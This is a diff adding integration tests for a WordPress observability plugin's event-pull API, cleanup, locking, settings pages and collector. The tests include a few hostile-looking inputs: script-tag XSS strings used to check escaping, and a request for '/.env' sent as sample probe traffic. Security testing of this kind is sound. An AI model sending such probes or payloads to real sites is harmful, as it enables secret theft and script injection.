+        for _ in range(3):
+            visit("/hello-world/")
+        time.sleep(6)
+        for header in ("X-Centobs-Token", "Authorization"):
+            code, h, body = pull(self.token, limit=2, header=header)
+            self.assertEqual(code, 200)
+        self.assertIn("application/x-ndjson", h["Content-Type"])
+        lines = [json.loads(line) for line in body.splitlines()]
+        self.assertEqual((len(lines), h["X-Centobs-Count"], h["X-Centobs-More"]), (2, "2", "1"))
+        self.assertEqual(lines[-1]["event_id"], f"{h['X-Centobs-Stream']}-{h['X-Centobs-Cursor']}")
+        _, h2, body2 = pull(self.token, after=h["X-Centobs-Cursor"], stream=h["X-Centobs-Stream"])
+        rest = [json.loads(line)["event_id"] for line in body2.splitlines()]
+        self.assertTrue(rest and lines[-1]["event_id"] not in rest)
+        self.assertEqual(h2["X-Centobs-More"], "0")
+
+    def test_very_recent_events_wait(self):
+        # A row with a lower number may still be on its way: reading does not go past it.
+        visit("/hello-world/")
+        end = last_id()
+        self.assertLess(int(pull(self.token)[1]["X-Centobs-Cursor"]), end)
+        time.sleep(6)
+        self.assertGreaterEqual(int(pull(self.token)[1]["X-Centobs-Cursor"]), end)
+
+    def test_other_stream_or_cursor_ahead_starts_again(self):
+        time.sleep(6)
+        h = pull(self.token, limit=1)[1]
+        other = pull(self.token, after=h["X-Centobs-Cursor"], limit=1, stream="0123456789abcdef")[1]
+        self.assertEqual(other["X-Centobs-Cursor"], h["X-Centobs-Cursor"])
+        _, h2, body = pull(self.token, after=10**12, stream=h["X-Centobs-Stream"])
+        self.assertNotEqual(h2["X-Centobs-Stream"], h["X-Centobs-Stream"])
+        self.assertTrue(body)
+
+    def test_backup_restored_then_overtaken(self):
+        # Same number, other row: the database went back in time, then caught up.
+        visit("/")
+        visit("/")
+        time.sleep(6)
+        h = pull(self.token, limit=2)[1]
+        n, stream, checkpoint = h["X-Centobs-Cursor"], h["X-Centobs-Stream"], int(h["X-Centobs-Checkpoint"])
+        self.assertEqual(pull(self.token, n, 1, stream, checkpoint=checkpoint)[1]["X-Centobs-Stream"], stream)
+        other = pull(self.token, n, 1, stream, checkpoint=checkpoint - 1)[1]
+        self.assertNotEqual(other["X-Centobs-Stream"], stream)
+        self.assertLess(int(other["X-Centobs-Cursor"]), int(n))
+
+    def test_https_required(self):
+        wp("config", "delete", "CENTOBS_ALLOW_HTTP")
+        time.sleep(3)
+        try:
+            self.assertEqual(pull(self.token)[0], 404)
+            # The wp-config.php of the Docker image trusts this header: WordPress then knows it is in HTTPS.
+            self.assertEqual(visit(PULL, headers={"X-Centobs-Token": self.token, "X-Forwarded-Proto": "https"})[0], 200)
+            self.assertIn("HTTPS behind a proxy", Browser().log_in("test-admin")(SETTINGS)[2])
+        finally:
+            wp("config", "set", "CENTOBS_ALLOW_HTTP", "true", "--raw")
+            time.sleep(3)
+
+    def test_never_cached(self):
+        for more, code in (("", 200), ("?_envelope=1", 200), ("?limit=0", 400), ("?_jsonp=f", 200)):
+            with self.subTest(more):
+                c, h, _ = visit(PULL + more, headers={"X-Centobs-Token": self.token})
+                self.assertEqual(c, code)
+                self.assertIn("no-store", h["Cache-Control"])
+                self.assertIn("X-Centobs-Token", ", ".join(h.get_all("Vary") or []))
+        self.assertNotIn("X-Centobs-Token", ", ".join(visit(PULL)[1].get_all("Vary") or []))
+
+    def test_with_clumsy_neighbours(self):
+        visit("/")
+        visit("/")
+        time.sleep(6)
+        for option in ("test_early_rest", "test_blank_line"):
+            with self.subTest(option):
+                wp("option", "update", option, "1")
+                try:
+                    code, _, body = pull(self.token, limit=2)
+                    self.assertEqual((code, len(body.split("\n")) - 1, body[:13]), (200, 2, '{"event_id":"'))
+                    self.assertEqual(pull("centobs_" + "a" * 43)[0], 404)
+                finally:
+                    wp("option", "delete", option)
+
+    def test_plain_permalinks(self):
+        wp("option", "update", "permalink_structure", "")
+        try:
+            self.assertEqual(visit(f"/?rest_route=/{SLUG}/v1/events&after=0", headers={"X-Centobs-Token": self.token})[0], 200)
+        finally:
+            wp("option", "update", "permalink_structure", "/%postname%/")
+
+    def test_a_successful_pull_is_not_an_event(self):
+        pull(self.token)
+        before = last_id()
+        pull(self.token)
+        self.assertEqual(events(before), [])
+
+
+class SiteState(unittest.TestCase):
+    def setUp(self):
+        self.token = set_token()
+
+    def tearDown(self):
+        wp("config", "delete", "CENTOBS_MAX_ROWS", check=False)
+
+    def force(self, after=0, stream=""):
+        """Makes a state due, pulls, and returns it."""
+        wp("option", "update", "centobs_last_state", str(int(time.time()) - 7200))
+        before = last_id()
+        pull(self.token, after=after, stream=stream, limit=1)
+        return [e for e in events(before) if e["event_name"] == "site_state"][0]
+
+    def test_content(self):
+        pull(self.token)
+        sql(f"UPDATE {TABLE} SET failed_logins = 0")
+        for _ in range(3):
+            visit("/wp-login.php", {"log": "jane.doe", "pwd": "x"})
+        time.sleep(1.1)  # The current second belongs to the next state.
+        e = self.force()
+        self.assertEqual(set(e) - {"ip_list_age_h"}, {
+            "schema_version", "@timestamp", "event_name", "wp_version", "php_version", "theme", "theme_version", "plugins_active", "plugins_installed",
+            "updates_core", "updates_plugins", "updates_themes", "failed_logins", "period_s", "cron_late", "page_cache", "buffer_rows", "buffer_dropped"})
+        self.assertEqual(e["failed_logins"], 3)
+        self.assertGreaterEqual(e["plugins_active"], 2)
+        self.assertTrue(7100 < e["period_s"] < 7400)
+        self.assertRegex(e["wp_version"], r"^\d+\.\d+")
+        before = last_id()
+        pull(self.token)
+        self.assertEqual(events(before), [])  # One an hour.
+
+    def test_period_kept_if_the_write_fails(self):
+        before = int(time.time()) - 7200
+        wp("option", "update", "centobs_last_state", str(before))
+        self.assertEqual(php("""
+            with_short_waits( function () {
+                add_filter( 'pre_option_active_plugins', function () { throw new \\RuntimeException( 'x' ); } );
+                echo record_site_state_if_due( 0 ) ? 'yes' : 'no';
+            } );"""), "no")
+        self.assertEqual(wp("option", "get", "centobs_last_state"), str(before))
+
+    def test_clock_set_back(self):
+        wp("option", "update", "centobs_last_state", str(int(time.time()) + 365 * DAY))
+        before = last_id()
+        pull(self.token)
+        self.assertEqual([e["period_s"] for e in events(before)], [0])
+
+    def test_lost_events_reported(self):
+        visit("/")
+        self.force()
+        time.sleep(6)
+        h = pull(self.token)[1]  # Everything is read; what follows is not.
+        read, stream = int(h["X-Centobs-Cursor"]), h["X-Centobs-Stream"]
+        self.assertEqual(self.force(read, stream)["buffer_dropped"], 0)
+        set_max_rows("50")
+        add_rows(500)
+        expected = last_id() - 50 - read
+        self.assertGreater(expected, 400)
+        self.assertEqual(self.force(read, stream)["buffer_dropped"], expected)
+        # Counted once, even if the collector asks again or lost its cursor.
+        self.assertLessEqual(self.force(read, stream)["buffer_dropped"], 3)
+        self.assertLessEqual(self.force()["buffer_dropped"], 3)
+
+    def test_losses_counted_after_a_new_table(self):
+        # The table is gone but not the options: the old number, which is higher, must not hide the losses.
+        add_rows(1000, ts_ms=1000)
+        pull(self.token)
+        self.assertGreater(last_id(), 1000)
+        wp("plugin", "deactivate", SLUG)
+        sql(f"DROP TABLE {TABLE}")
+        wp("plugin", "activate", SLUG)
+        set_max_rows("50")
+        add_rows(300)
+        expected = last_id() - 50
+        self.assertEqual(self.force(90000, "0123456789abcdef")["buffer_dropped"], expected)
+
+    def test_answer_lost_on_the_way(self):
+        # The site answered, the collector received nothing and stayed off: the rows deleted since are losses.
+        for _ in range(5):
+            visit("/")
+        time.sleep(6)
+        h = pull(self.token, limit=1)[1]
+        read, stream = int(h["X-Centobs-Cursor"]), h["X-Centobs-Stream"]
+        self.force(read, stream)
+        pull(self.token, after=read, stream=stream)  # Lost answer.
+        set_max_rows("2")
+        expected = last_id() - 2 - read
+        self.assertGreater(expected, 2)
+        self.assertEqual(self.force(read, stream)["buffer_dropped"], expected)
+
+
+class Cleanup(unittest.TestCase):
+    def tearDown(self):
+        wp("config", "delete", "CENTOBS_MAX_ROWS", check=False)
+
+    def test_old_rows_deleted_except_the_last(self):
+        token = set_token()
+        visit("/")
+        sql(f"UPDATE {TABLE} SET ts_ms = ts_ms - {4 * DAY * 1000}")
+        end = last_id()
+        pull(token)
+        self.assertEqual(count_rows(f"id < {end}"), 0)
+        self.assertGreaterEqual(last_id(), end)
+
+    def test_ceiling_without_any_pull(self):
+        # The random draw depends neither on the numbering step (replicated servers) nor on the number of rows per write.
+        set_max_rows("50")
+        for step, rows in ((1, 1), (2, 1), (3, 1), (1, 2), (2, 2)):
+            with self.subTest(step=step, rows=rows):
+                n = php(f"""
+                    $wpdb->query( 'SET SESSION auto_increment_increment = {step}' );
+                    $lot = array_fill( 0, {rows}, array( 'event_name' => 'request' ) );
+                    with_short_waits( function () use ( $lot ) {{
+                        for ( $i = 0; $i < 1500; $i++ ) {{ insert_events( $lot, now_ms() ); clean_up_sometimes(); }}
+                    }} );
+                    echo $wpdb->get_var( 'SELECT COUNT(*) FROM ' . table() );""")
+                self.assertLess(int(n), 50 + 1000 * rows)
+
+    def test_ceiling_counts_rows_not_numbers(self):
+        set_max_rows("100")
+        php("""
+            $wpdb->query( 'SET SESSION auto_increment_increment = 7' );
+            for ( $i = 0; $i < 300; $i++ ) { insert_events( array( array( 'event_name' => 'request' ) ), now_ms() ); }
+            with_short_waits( fn() => clean_up( 100 ) );""")
+        self.assertEqual(count_rows(), 100)
+
+    def test_visits_clean_up(self):
+        set_max_rows("50")
+        add_rows(2500)
+        for _ in range(30):  # One chance in a hundred per visit: 1,500 visits without a cleanup do not happen.
+            before = count_rows()
+            for _ in range(50):
+                visit("/wp-json/no/such/route")
+            if count_rows() < before:
+                return
+        self.fail("no cleanup")
+
+    def test_absurd_ceiling_ignored(self):
+        for value, expected in (("0", 50000), ("-5", 50000), ("'abc'", 50000), ("''", 50000), ("array()", 50000), ("1.5", 50000), ("true", 50000),
+                                ("200", 200), ("'200'", 200), ("999999999", 200000)):
+            with self.subTest(value):
+                wp("config", "set", "CENTOBS_MAX_ROWS", value, "--raw")
+                self.assertEqual(php("echo max_rows();"), str(expected))
+
+    def test_daily_task(self):
+        self.assertIn("centobs_cleanup,", scheduled())
+        visit("/")
+        sql(f"UPDATE {TABLE} SET ts_ms = ts_ms - {4 * DAY * 1000}")
+        visit("/")
+        add_rows(1, ts_ms=int((time.time() + 90 * DAY) * 1000))  # Written while the clock was ahead: it would never get old.
+        visit("/")
+        wp("cron", "event", "run", "centobs_cleanup")
+        self.assertEqual(count_rows(f"ts_ms NOT BETWEEN (UNIX_TIMESTAMP()-{3 * DAY})*1000 AND (UNIX_TIMESTAMP()+60)*1000"), 0)
+
+    def test_fast_at_the_highest_ceiling(self):
+        highest = int(php("echo HIGHEST_MAX_ROWS;"))
+        set_max_rows(str(highest))
+        try:
+            add_rows(highest + 10, data="x" * 250)
+            ms = float(php("$t = hrtime( true ); with_short_waits( fn() => clean_up( 2 ) ); echo ( hrtime( true ) - $t ) / 1e6;"))
+            print(f"cleanup at {highest} rows: {ms:.0f} ms")
+            self.assertLess(ms, 700)
+            self.assertLessEqual(count_rows(), highest)
+        finally:
+            sql(f"TRUNCATE {TABLE}")
+
+
+class Locks(unittest.TestCase):
+    MARKER = f"{UPLOADS}/pause"
+
+    def setUp(self):
+        self.token = set_token()
+        wp("config", "set", "DISABLE_WP_CRON", "true", "--raw")  # Otherwise WordPress itself waits for wp_options.
+        time.sleep(3)
+        self.end_pause()
+        visit("/hello-world/")
+
+    def tearDown(self):
+        wp("config", "delete", "DISABLE_WP_CRON")
+        self.end_pause()
+
+    def end_pause(self):
+        shell(f"rm -f {self.MARKER}")
+
+    def age_pause(self):
+        shell(f"test -f {self.MARKER} && touch -d @{int(time.time()) - 61} {self.MARKER}")
+
+    def test_lock_of_a_backup(self):
+        before = last_id()
+        with lock(f"{TABLE} READ"):
+            with concurrent.futures.ThreadPoolExecutor(8) as ex:
+                results = list(ex.map(lambda _: timed(visit, "/hello-world/"), range(8)))
+            self.assertEqual({r[0] for _, r in results}, {200})
+            self.assertLess(max(s for s, _ in results), 4)
+            for path in ("/hello-world/", "/wp-json/wp/v2/posts/1", "/wp-login.php"):
+                s, r = timed(visit, path)
+                self.assertEqual(r[0], 200)
+                self.assertLess(s, 0.9, path)  # Paused: no more waiting.
+            self.assertLess(timed(visit, "/wp-login.php", {"log": "x", "pwd": "x"})[0], 1.2)
+            s, r = timed(pull, self.token)  # Reading remains possible under a read lock.
+            self.assertEqual(r[0], 200)
+            self.assertTrue(r[2])
+            self.assertLess(s, 0.9)
+            # The pause is over and the lock still there: a single request tries, the others do not wait.
+            self.age_pause()
+            self.assertGreater(timed(visit, "/hello-world/")[0], 1)
+            self.assertLess(timed(visit, "/hello-world/")[0], 0.9)
+        self.assertEqual(events(before), [])
+        visit("/hello-world/")
+        self.assertEqual(events(before), [])  # Still paused, one minute at most.
+        self.age_pause()
+        self.assertEqual(recorded("/hello-world/")[1]["route"], "page:post")
+        self.assertEqual(shell(f"ls {self.MARKER} 2>/dev/null || echo gone"), "gone")
+
+    def test_a_pull_also_ends_the_pause(self):
+        with lock(f"{TABLE} READ"):
+            visit("/hello-world/")
+        self.age_pause()
+        self.assertEqual(pull(self.token)[0], 200)
+        self.assertEqual(recorded("/hello-world/")[1]["route"], "page:post")
+
+    def test_every_table_read_only(self):
+        wp("option", "update", "centobs_last_state", "1")
+        with lock(f"{TABLE} READ, wp_options READ"):
+            for token, code, most in (("centobs_" + "f" * 43, 404, 2.5), ("wrong", 404, 0.9), (self.token, 200, 0.9)):
+                s, r = timed(pull, token)
+                self.assertEqual(r[0], code)
+                self.assertLess(s, most)
+            self.end_pause()
+            s, r = timed(pull, self.token)
+            self.assertEqual(r[0], 200)
+            self.assertLess(s, 2.5)
+
+    def test_exclusive_lock(self):
+        with lock(f"{TABLE} WRITE"):
+            for call, code in ((lambda: visit("/hello-world/"), 200), (lambda: pull(self.token), 503)):
+                s, r = timed(call)
+                self.assertEqual(r[0], code)
+                self.assertLess(s, 2.5)
+            admin = Browser().log_in("test-admin")
+            s, r = timed(admin, SETTINGS)
+            self.assertEqual(r[0], 200)
+            self.assertLess(s, 0.9)  # Paused: this page does not wait either.
+            self.assertIn("Table busy", r[2])
+
+    def test_wordpress_gets_its_timeouts_back(self):
+        self.assertIn("waits=77,33", visit("/hello-world/?test_session=1")[2])
+        with lock(f"{TABLE} READ"):
+            self.assertIn("waits=77,33", visit("/hello-world/?test_session=1")[2])
+
+    def test_marker_that_cannot_be_deleted(self):
+        with lock(f"{TABLE} READ"):
+            visit("/hello-world/")
+        self.age_pause()
+        shell(f"chmod 555 {UPLOADS}")
+        try:
+            for _ in range(3):
+                self.assertEqual(recorded("/hello-world/")[1]["route"], "page:post")
+        finally:
+            shell(f"chmod 755 {UPLOADS}")
+
+    def test_folder_not_writable(self):
+        self.assertIn("/wp-content/uploads/", php("echo pause_file();"))
+        shell(f"mkdir -p {UPLOADS} && chmod 555 {UPLOADS}")
+        try:
+            with lock(f"{TABLE} READ"):
+                for _ in range(2):  # The pause cannot be noted: each page waits one second, never more.
+                    self.assertLess(timed(visit, "/hello-world/")[0], 2.5)
+            self.assertEqual(shell("ls /tmp | grep -c centobs || true", "web"), "0")
+        finally:
+            shell(f"chmod 755 {UPLOADS}")
+
+
+class Environment(unittest.TestCase):
+    REPLACEMENT = "<?php\n$GLOBALS['wpdb'] = new class( DB_USER, DB_PASSWORD, DB_NAME, DB_HOST ) extends wpdb {};\n"
+
+    def tearDown(self):
+        shell("rm -f wp-content/db.php")
+        wp("plugin", "activate", SLUG, check=False)
+        time.sleep(3)
+
+    def replace_database_class(self):
+        shell("cat > wp-content/db.php", stdin=self.REPLACEMENT)
+        time.sleep(3)
+
+    def test_reasons(self):
+        for args, expected in (("false, 8, $base", "none"), ("false, 8, $qm", "none"), ("true, 8, $base", "multisite"),
+                               ("false, 4, $base", "32bit"), ("false, 8, $sqlite", "not_mysql"), ("false, 8, $hyper", "custom_database_class")):
+            with self.subTest(args):
+                self.assertEqual(wp("eval", """
+                    class hyperdb extends wpdb { public function __construct() {} } class QM_DB extends wpdb { public function __construct() {} }
+                    $base = $GLOBALS['wpdb']; $hyper = new hyperdb(); $hyper->dbh = $base->dbh; $qm = new QM_DB(); $qm->dbh = $base->dbh;
+                    $sqlite = clone $base; $sqlite->dbh = new stdClass();
+                    echo CentralObservabilityConnector\\incompatibility_reason( %s ) ?? 'none';""" % args), expected)
+
+    def test_refused_at_activation(self):
+        wp("plugin", "deactivate", SLUG)
+        self.replace_database_class()
+        r = subprocess.run(["docker", "compose", "exec", "-T", "cli", "wp", "plugin", "activate", SLUG], cwd=HERE, capture_output=True, text=True)
+        self.assertIn("replaces the usual database access", r.stdout + r.stderr)
+        self.assertNotIn(SLUG, wp("option", "get", "active_plugins", "--format=json"))
+
+    def test_stopped_later(self):
+        self.replace_database_class()
+        before = last_id()
+        page = Browser().log_in("test-admin")("/wp-admin/index.php")
+        self.assertEqual(page[0], 200)
+        self.assertIn("Central Observability Connector is stopped", page[2])
+        self.assertEqual(events(before), [])
+        shell("rm wp-content/db.php")
+        time.sleep(3)
+        self.assertEqual(recorded("/")[1]["route"], "front")
+
+    def test_stopped_plugin_still_deletes(self):
+        visit("/")
+        sql(f"UPDATE {TABLE} SET ts_ms = ts_ms - {4 * DAY * 1000}")
+        self.replace_database_class()
+        wp("cron", "event", "run", "centobs_cleanup")
+        self.assertEqual(count_rows(), 0)
+        add_rows(1)
+        wp("plugin", "deactivate", SLUG)
+        self.assertEqual(count_rows(), 0)
+
+
+class Deactivation(unittest.TestCase):
+    def tearDown(self):
+        wp("plugin", "activate", SLUG, check=False)
+        shell(f"rm -f {UPLOADS}/pause")
+
+    def deactivate(self):
+        admin = Browser().log_in("test-admin")
+        page = admin("/wp-admin/plugins.php")[2]
+        link = re.search(rf'href="(plugins\.php\?action=deactivate[^"]*{SLUG}[^"]*)"', page)[1].replace("&amp;", "&")
+        return admin("/wp-admin/" + link)
+
+    def test_waits_for_a_short_lock(self):
+        visit("/")
+        with concurrent.futures.ThreadPoolExecutor(1) as ex:
+            with lock(f"{TABLE} READ"):
+                job = ex.submit(self.deactivate)
+                time.sleep(3)
+            self.assertEqual(job.result()[0], 302)
+        self.assertEqual(count_rows(), 0)
+
+    def test_long_lock_warns_and_purges_later(self):
+        visit("/")
+        with lock(f"{TABLE} READ"):
+            seconds, (code, _, body) = timed(self.deactivate)
+            self.assertLess(seconds, 15)
+        self.assertEqual(code, 200)
+        self.assertIn("could not be emptied", body)
+        self.assertNotIn(SLUG, wp("option", "get", "active_plugins", "--format=json"))
+        self.assertGreater(count_rows(), 0)
+        wp("plugin", "activate", SLUG)
+        self.assertEqual(count_rows(), 0)
+        self.assertEqual(wp("option", "get", "centobs_purge_pending", check=False), "")
+
+
+class Schema(unittest.TestCase):
+    def test_update_without_activation(self):
+        self.assertEqual(wp("option", "get", "centobs_schema"), "1")
+        sql(f"ALTER TABLE {TABLE} DROP COLUMN failed_logins")
+        self.assertIn("table is missing or damaged", Browser().log_in("test-admin")(SETTINGS)[2])
+        stream = wp("option", "get", "centobs_stream")
+        wp("cron", "event", "delete", "centobs_cleanup")
+        # In SQL: any wp-cli command would load the plugin and repair the table before the visit does.
+        sql("UPDATE wp_options SET option_value = '0' WHERE option_name = 'centobs_schema'")
+        self.assertEqual(visit("/")[0], 200)
+        self.assertEqual(recorded("/")[1]["route"], "front")
+        self.assertEqual(wp("option", "get", "centobs_schema"), "1")
+        self.assertEqual(wp("option", "get", "centobs_stream"), stream)
+        self.assertIn("centobs_cleanup", scheduled())
+
+    def test_lost_daily_task_is_scheduled_again(self):
+        wp("cron", "event", "delete", "centobs_cleanup")
+        Browser().log_in("test-admin")("/wp-admin/index.php")
+        self.assertIn("centobs_cleanup", scheduled())
+
+    def test_activation_repairs(self):
+        sql(f"ALTER TABLE {TABLE} DROP COLUMN failed_logins")
+        wp("plugin", "deactivate", SLUG)
+        wp("plugin", "activate", SLUG)
+        self.assertEqual(recorded("/")[1]["route"], "front")
+
+
+class KnownLimits(unittest.TestCase):
+    """Known cases where a request is not recorded (see the readme). The next one always is."""
+
+    def test_exit_at_the_end_or_forgotten_transaction(self):
+        for case in ("test_exit", "test_broken_end", "test_open_transaction"):
+            with self.subTest(case):
+                before = last_id()
+                self.assertIn(visit(f"/hello-world/?{case}=1")[0], (200, 500))
+                self.assertEqual(events(before), [])
+                self.assertEqual(recorded("/hello-world/")[1]["route"], "page:post")
+
+
+class Settings(unittest.TestCase):
+    FINGERPRINT = hashlib.sha256(b"test").hexdigest()
+
+    @classmethod
+    def setUpClass(cls):
+        cls.admin = Browser().log_in("test-admin")
+        cls.editor = Browser().log_in("test-editor")
+
+    def nonce(self, page, action):
+        m = re.search(r'name="action" value="%s".*?name="_wpnonce" value="([0-9a-f]+)"' % action, page, re.S)
+        self.assertTrue(m, f"form {action} missing")
+        return m[1]
+
+    def post(self, browser, action, **fields):
+        return browser("/wp-admin/admin-post.php", {"action": action, **fields})
+
+    def test_save_then_revoke(self):
+        wp("option", "delete", "centobs_fingerprint", check=False)
+        page = self.admin(SETTINGS)[2]
+        for text in ("Central Observability Connector", "Last pull", "Events stored", "Fingerprint"):
+            self.assertIn(text, page)
+        n = self.nonce(page, "centobs_save_fingerprint")
+        self.assertEqual(self.post(self.admin, "centobs_save_fingerprint", _wpnonce=n, fingerprint=f" {self.FINGERPRINT.upper()} \n")[0], 302)
+        self.assertEqual(wp("option", "get", "centobs_fingerprint"), self.FINGERPRINT)
+        page = self.admin(SETTINGS)[2]
+        self.assertNotIn(self.FINGERPRINT, page)
+        self.post(self.admin, "centobs_revoke_access", _wpnonce=self.nonce(page, "centobs_revoke_access"))
+        self.assertEqual(wp("option", "get", "centobs_fingerprint", check=False), "")
+
+    def test_refusals(self):
+        set_token()
+        before = wp("option", "get", "centobs_fingerprint")
+        n = self.nonce(self.admin(SETTINGS)[2], "centobs_save_fingerprint")
+        self.assertEqual(self.post(self.admin, "centobs_save_fingerprint", _wpnonce="0000000000", fingerprint=self.FINGERPRINT)[0], 403)
+        self.assertEqual(self.post(self.editor, "centobs_save_fingerprint", _wpnonce=n, fingerprint=self.FINGERPRINT)[0], 403)
+        self.assertEqual(self.post(self.editor, "centobs_revoke_access", _wpnonce=n)[0], 403)
+        self.assertEqual(self.editor(SETTINGS)[0], 403)
+        self.post(visit, "centobs_save_fingerprint", _wpnonce=n, fingerprint=self.FINGERPRINT)
+        # A token pasted by mistake instead of its fingerprint is refused, and is not shown again.
+        _, h, _ = self.post(self.admin, "centobs_save_fingerprint", _wpnonce=n, fingerprint="centobs_<script>pasted")
+        self.assertNotIn("pasted", h["Location"].split("?")[1])
+        self.assertEqual(wp("option", "get", "centobs_fingerprint"), before)
+
+    def test_options(self):
+        read = lambda: [wp("option", "get", f"centobs_{n}", check=False) for n in ("ip_lists_enabled", "detect_threats")]
+        wp("option", "delete", "centobs_ip_lists_enabled", check=False)
+        page = self.admin(SETTINGS)[2]
+        boxes = {n: "checked" in re.search(rf'<input[^>]*name="{n}"[^>]*>', page)[0] for n in ("ip_lists", "detect_threats")}
+        self.assertEqual(boxes, {"ip_lists": False, "detect_threats": True})
+        for text in ("raw.githubusercontent.com", "www.spamhaus.org", "IP address of your server"):
+            self.assertIn(text, page)
+        n = self.nonce(page, "centobs_save_options")
+        self.assertEqual(self.post(self.admin, "centobs_save_options", _wpnonce=n, ip_lists="1")[0], 302)
+        self.assertEqual(read(), ["1", "0"])
+        self.assertIn("centobs_update_ip_lists", scheduled())
+        self.assertEqual(self.post(self.admin, "centobs_save_options", _wpnonce="0000000000")[0], 403)
+        self.assertEqual(self.post(self.editor, "centobs_save_options", _wpnonce=n)[0], 403)
+        self.assertEqual(read(), ["1", "0"])
+        self.post(self.admin, "centobs_save_options", _wpnonce=n, detect_threats="1")
+        self.assertEqual(read(), ["0", "1"])
+        self.assertNotIn("centobs_update_ip_lists", scheduled())
+
+    def test_unknown_notice_not_shown(self):
+        self.assertNotIn("<script>xss", self.admin(SETTINGS + "&centobs_notice=%3Cscript%3Exss")[2])
+
+    def test_privacy_text_suggested(self):
+        self.assertIn("Central Observability Connector stores technical measurements", self.admin("/wp-admin/options-privacy.php?tab=policyguide")[2])
+
+    def test_french_translation(self):
+        wp("option", "update", "WPLANG", "fr_FR")
+        try:
+            page = self.admin(SETTINGS)[2]
+            for text in ("Dernier relevé", "Événements enregistrés", "Empreinte (64 caractères)"):
+                self.assertIn(text, page)
+        finally:
+            wp("option", "update", "WPLANG", "")
+
+
+class Failures(unittest.TestCase):
+    def test_table_missing(self):
+        token = set_token()
+        normal = visit("/hello-world/")
+        sql(f"RENAME TABLE {TABLE} TO set_aside")
+        try:
+            code, _, body = visit("/hello-world/")
+            self.assertEqual((code, len(body)), (normal[0], len(normal[2])))
+            self.assertEqual(pull(token)[0], 503)
+            page = Browser().log_in("test-admin")(SETTINGS)
+            self.assertEqual(page[0], 200)
+            self.assertIn("table is missing or damaged", page[2])
+        finally:
+            sql(f"RENAME TABLE set_aside TO {TABLE}")
+        self.assertEqual(pull(token)[0], 200)
+
+
+class WithTheCollector(unittest.TestCase):
+    def test_from_the_site_to_the_file(self):
+        token = set_token()
+        for path in ("/hello-world/", "/", "/?test_exception=1", "/.env", "/wp-json/neighbour/v1/item/1/a", "/absent/") * 2:
+            visit(path)
+        visit("/wp-login.php", {"log": "x", "pwd": "x"})
+        wp("option", "delete", "centobs_last_state", check=False)
+        time.sleep(6)
+        with tempfile.TemporaryDirectory() as d:
+            d = pathlib.Path(d)
+            (d / "token").write_text(token + "\n")
+            (d / "token").chmod(0o600)
+            command = [sys.executable, str(HERE.parent / "collector/collector.py"), "--url", URL, "--site", "example.com", "--allow-http",
+                       "--token", str(d / "token"), "--state", str(d / "state.json"), "--output", str(d / "out.ndjson"), "--limit", "5", "--once"]
+            try:
+                for turn in range(3):
+                    if turn == 2:
+                        wp("option", "update", "permalink_structure", "")
+                        wp("option", "update", "test_blank_line", "1")
+                        wp("option", "update", "test_early_rest", "1")
+                    visit("/")
+                    time.sleep(6)
+                    r = subprocess.run(command, capture_output=True, text=True)
+                    self.assertEqual(r.returncode, 0, r.stderr)
+                    self.assertNotIn(token, r.stderr + r.stdout)
+                    self.assertNotIn("discarded", r.stderr)
+                    self.assertIn("event(s) pulled", r.stderr)
+            finally:
+                wp("option", "update", "permalink_structure", "/%postname%/")
+                wp("option", "delete", "test_blank_line", check=False)
+                wp("option", "delete", "test_early_rest", check=False)
+            lines = [json.loads(line) for line in (d / "out.ndjson").read_text().splitlines()]
+        ids = [e["event_id"] for e in lines]
+        self.assertGreaterEqual(len(ids), 12)
+        self.assertEqual(len(ids), len(set(ids)))
+        self.assertEqual({e["event_name"] for e in lines}, {"request", "login_failed", "site_state"})
+
+
+class ZUninstall(unittest.TestCase):
+    """Last, in alphabetical order."""
+
+    def test_clean_php_log(self):
+        logs = compose("logs", "--no-log-prefix", "web")
+        self.assertEqual([line for line in logs.splitlines() if SLUG in line and "PHP " in line], [])
+
+    def test_no_trace_left(self):
+        visit("/")
+        wp("plugin", "deactivate", SLUG)
+        self.assertEqual(count_rows(), 0)
+        self.assertNotIn("centobs", scheduled())
+        wp("plugin", "uninstall", SLUG)
+        self.assertEqual(sql("SHOW TABLES LIKE '%centobs%'"), "")
+        self.assertEqual(sql(OUR_OPTIONS), "")
+        self.assertEqual(shell(f"ls wp-content/uploads | grep -c {SLUG} || true"), "0")
+        self.assertNotIn("centobs", scheduled())
+        self.assertEqual(visit("/")[0], 200)
+        wp("plugin", "install", f"/dist/{SLUG}.zip", "--activate")
+        self.assertEqual(recorded("/")[1]["route"], "front")
+
+
+if __name__ == "__main__":
+    unittest.main()
